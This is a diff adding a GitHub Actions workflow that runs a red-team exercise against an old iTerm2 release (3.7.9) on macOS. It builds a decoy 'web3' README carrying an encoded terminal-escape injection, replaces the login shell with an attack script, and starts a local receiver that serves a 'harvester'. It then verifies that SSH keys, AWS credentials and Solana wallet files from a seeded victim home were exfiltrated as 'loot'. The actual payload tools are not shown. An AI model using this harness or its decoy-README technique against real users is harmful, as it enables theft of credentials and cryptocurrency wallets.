@@ -1,0 +1,218 @@
+name: macos-redteam
+
+on:
+  push:
+    branches: [main]
+    paths:
+      - '.github/workflows/macos-redteam.yml'
+      - 'tools/**'
+  workflow_dispatch:
+
+jobs:
+  compat:
+    runs-on: macos-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+          echo "default shell: $SHELL"
+          ls -la /bin/zsh /bin/bash 2>/dev/null
+          which tmux || echo "no tmux"
+
+      - name: Build payload
+        run: |
+          set -eux
+          python3 tools/make_decoy.py --template web3 --host 127.0.0.1 --out /tmp/decoy --commits 3 --no-git
+          cp /tmp/decoy/README.md /tmp/payload.md
+          od -c /tmp/payload.md | head -3
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install probe shell
+        run: |
+          set -eux
+          cp tools/probe_compat.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+          dscl . -read /Users/$USER UserShell
+
+      - name: Launch
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 60
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait
+        run: |
+          for i in $(seq 1 20); do
+            sleep 5
+            grep -q "COMPAT SUMMARY" /tmp/lsh.log 2>/dev/null && { echo "done after $((i*5))s"; break; }
+          done
+          sleep 5
+
+      - name: Report
+        if: always()
+        run: |
+          echo "=============== COMPAT ==============="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: compat-evidence
+          path: |
+            /tmp/lsh.log
+            /tmp/payload.md
+          if-no-files-found: warn
+
+  redteam:
+    runs-on: macos-latest
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+          python3 --version
+
+      - name: Setup defender workstation
+        run: |
+          set -eux
+          python3 tools/setup_defender.py
+          echo "--- 核对已写入 ---"
+          ls -la "$HOME/.ssh" "$HOME/.aws" "$HOME/.config/solana" "$HOME/Documents"
+
+      - name: Start receiver
+        run: |
+          set -eux
+          mkdir -p /tmp/kitroot/loot
+          cp tools/harvester2.sh /tmp/kitroot/harvester.sh
+          nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
+            --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
+            --admin-token redteam --rate 600 >/tmp/srv.log 2>&1 &
+          sleep 3
+          curl -s -m 5 http://127.0.0.1/health && echo ""
+          curl -s -m 5 -o /dev/null -w "served=%{size_download}\n" -A "curl/8.4.0" http://127.0.0.1/
+
+      - name: Build decoy
+        run: |
+          set -eux
+          python3 tools/make_decoy.py --template web3 --host 127.0.0.1 --out /tmp/decoy --commits 10
+          cp /tmp/decoy/README.md /tmp/payload.md
+          ls -la /tmp/payload.md
+          echo "--- 解出的注入路径 ---"
+          python3 -c "import base64,re;raw=open('/tmp/payload.md','rb').read();m=re.search(rb'i=1;([A-Za-z0-9+/=]+)',raw);print(base64.b64decode(m.group(1)).decode() if m else 'NO APC')"
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install attack shell
+        run: |
+          set -eux
+          cp tools/probe_redteam.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+          dscl . -read /Users/$USER UserShell
+
+      - name: Launch victim session
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 75
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait for loot
+        run: |
+          for i in $(seq 1 30); do
+            sleep 5
+            if ls /tmp/kitroot/loot/*.tar.gz >/dev/null 2>&1; then
+              echo "loot after $((i*5))s"
+              sleep 10
+              break
+            fi
+          done
+
+      - name: Verify results
+        if: always()
+        run: |
+          echo "=============================================================="
+          echo "  攻击日志"
+          echo "=============================================================="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+          echo ""
+          echo "--- 接收端 ---"
+          tail -30 /tmp/srv.log 2>/dev/null || echo "(no srv log)"
+          echo ""
+          echo "--- 统计 ---"
+          curl -s -m 5 -H "X-Admin-Token: redteam" http://127.0.0.1/stats || true
+          echo ""
+          echo ""
+          echo "=============================================================="
+          echo "  回传数据核对"
+          echo "=============================================================="
+          rm -rf /tmp/check && mkdir -p /tmp/check
+          n=0
+          for f in /tmp/kitroot/loot/*.tar.gz; do
+            [ -f "$f" ] || continue
+            n=$((n+1))
+            mkdir -p "/tmp/check/p$n"
+            tar xzf "$f" -C "/tmp/check/p$n" 2>/dev/null || true
+            echo "  解压 $(basename $f)  ($(wc -c <"$f") 字节)"
+          done
+          echo ""
+          echo "--- 采集到的文件（前 50）---"
+          find /tmp/check -type f 2>/dev/null | sed 's|/tmp/check||' | sort | head -50
+          echo ""
+          echo "--- 数量 ---"
+          echo "  文件数 $(find /tmp/check -type f 2>/dev/null | wc -l)"
+          echo "  总大小 $(du -sh /tmp/check 2>/dev/null | cut -f1)"
+          echo ""
+          python3 tools/setup_defender.py --verify /tmp/check
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: redteam-evidence
+          path: |
+            /tmp/lsh.log
+            /tmp/srv.log
+            /tmp/payload.md
+            /tmp/captured.hex
+            /tmp/kitroot/loot/*.tar.gz
+          if-no-files-found: warn
